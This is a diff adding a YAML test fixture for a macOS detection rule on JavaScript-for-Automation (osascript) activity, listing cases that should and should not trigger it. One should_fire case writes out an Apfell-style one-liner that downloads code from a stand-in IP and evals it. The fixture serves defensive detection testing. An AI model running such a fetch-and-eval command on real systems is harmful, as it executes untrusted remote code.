@@ -1,0 +1,20 @@
+should_fire:
+  - name: Apfell style download and eval through NSData
+    events:
+      - exec: osascript -l JavaScript -e "eval(ObjC.unwrap($.NSString.alloc.initWithDataEncoding($.NSData.dataWithContentsOfURL($.NSURL.URLWithString('http://203.0.113.5/a')),$.NSUTF8StringEncoding)))"
+  - name: JXA script run from a hidden tmp folder
+    events:
+      - exec: osascript -l JavaScript /private/tmp/.x/run.js
+  - name: ObjC.import of Foundation
+    events:
+      - exec: osascript -l JavaScript -e "ObjC.import('Foundation'); $.NSFileManager.defaultManager.contentsOfDirectoryAtPathError('/Users/alice', null)"
+should_not_fire:
+  - name: JXA controlling Music
+    events:
+      - exec: {cmd: "osascript -l JavaScript -e \"Application('Music').playpause()\"", cwd: /tmp}
+  - name: JXA script from the user's Scripts folder
+    events:
+      - exec: osascript -l JavaScript /Users/alice/Library/Scripts/tabs.js
+  - name: plain AppleScript mentioning ObjC in a string
+    events:
+      - exec: osascript -e 'display notification "ObjC.import is not used here"'
